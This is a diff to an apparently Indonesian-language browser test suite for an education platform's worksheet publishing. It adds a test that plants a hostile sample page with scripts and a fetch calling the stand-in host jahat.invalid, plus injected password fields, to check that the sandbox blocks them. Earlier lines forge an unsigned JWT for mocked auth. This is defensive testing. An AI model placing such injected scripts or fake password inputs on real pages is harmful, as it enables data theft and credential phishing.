@@ -16,10 +16,10 @@ const env = { DB, MEDIA, ASSETS: { fetch: async () => new Response('') }, ALLOWE
 const b64 = o => Buffer.from(JSON.stringify(o)).toString('base64url'), T = b64({ alg: 'HS256', typ: 'JWT' }) + '.' + b64({ sub: UID, role: 'authenticated', aud: 'authenticated', exp: Math.floor(Date.now() / 1000) + 3600, iss: URLDB + '/auth/v1', email: 'a@x.id' }) + '.c2ln';
 globalThis.fetch = async (u, i = {}) => String(u) === URLDB + '/auth/v1/user' ? Response.json({ id: UID, email: 'a@x.id' }) : String(u).endsWith('/rpc/server_edu') ? Response.json(JSON.parse(i.body).p_action === 'entitlement' ? { status: 'active', plan: 'studio', features: ['learning-media-studio', 'lesson-planner', 'quiz-studio', 'studio', 'worksheet-studio'], docs_limit: 9, storage_mb: 50, submissions_month: 500 } : { ok: true }) : new Response('', { status: 599 });
 const api = (p, init = {}) => w.fetch(new Request(WEB + p, { ...init, headers: { Authorization: 'Bearer ' + T, ...(init.headers || {}) } }), env, { waitUntil: p => p });
-let putus = false; const kiriman = [];
+let putus = false; const kiriman = [], luar = [];
 const jalur = async r => {
   const q = r.request(), u = new URL(q.url());
-  if (u.origin !== WEB) return r.abort();
+  if (u.origin !== WEB) { luar.push(q.resourceType() + ' ' + u.hostname); return r.abort(); }
   if (putus && u.pathname.startsWith('/api/')) return r.abort();
   if (q.method() === 'POST' && q.postData()) kiriman.push(JSON.parse(q.postData()));
   const h = { ...q.headers() }; delete h.host;
@@ -120,4 +120,13 @@ const foto = async (p, nama) => { for (const f of p.frames()) await f.evaluate((
 }
 { const r = await w.fetch(new Request(EP, { method: 'POST', body: JSON.stringify({ format: 'rutus-worksheet-submit', attempt: 'z', worksheet: { id: 'w9', title: 'x', version: 1 }, student: { name: 'Nilai Aneh' }, result: { score: 99999, correct: -5, wrong: 'abc' }, rows: [] }) }), env, { waitUntil: p => p }); const x = (await hasil()).find(y => y.name === 'Nilai Aneh'); ok((await r.json()).ok && x.result.score === 100 && x.result.correct === 0 && x.result.wrong === 0, 'nilai di luar 0 sampai 100 dirapikan'); }
 ok(!galat.length, 'tidak ada galat skrip di halaman murid', galat.join(' | '));
+{
+  const url = await terbit('worksheet-studio', 'Halaman Nakal', `<!doctype html><html lang="id"><head><meta charset="utf-8"><title>x</title><link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Nunito"><link rel="stylesheet" href="https://jahat.invalid/a.css"><script src="https://jahat.invalid/a.js"></script></head><body><p id="t">belum</p><input type="password" id="s1"><input type="PASSWORD" id="s2" style="display:block"><input type="text" id="s3"><script>document.getElementById('t').textContent='jalan';var s=document.createElement('script');s.src='https://jahat.invalid/b.js';document.head.appendChild(s);var i=document.createElement('input');i.type='password';i.id='s4';document.body.appendChild(i);fetch('https://jahat.invalid/c').catch(function(){})</script></body></html>`);
+  luar.length = 0; const c = await perangkat(), p = await buka(c, url); await isi(p).locator('#s3').waitFor({ timeout: 8000 }); await p.waitForTimeout(600);
+  ok(await isi(p).locator('#t').innerText() === 'jalan', 'halaman guru: skrip di dalam berkas tetap jalan');
+  ok(!luar.some(x => x.includes('jahat')), 'halaman guru: skrip, gaya, dan sambungan ke situs lain diblokir', luar.join(', '));
+  ok(luar.some(x => x.includes('fonts.googleapis.com')), 'halaman guru: huruf Google tetap boleh dimuat', luar.join(', '));
+  ok((await Promise.all(['s1', 's2', 's4'].map(x => isi(p).locator('#' + x).isVisible()))).every(x => !x) && await isi(p).locator('#s3').isVisible(), 'halaman guru: isian kata sandi tidak tampil, isian biasa tetap tampil');
+  await c.close();
+}
 await b.close(); console.log(gagal ? `GAGAL ${gagal}` : 'SEMUA LULUS'); process.exit(gagal ? 1 : 0);
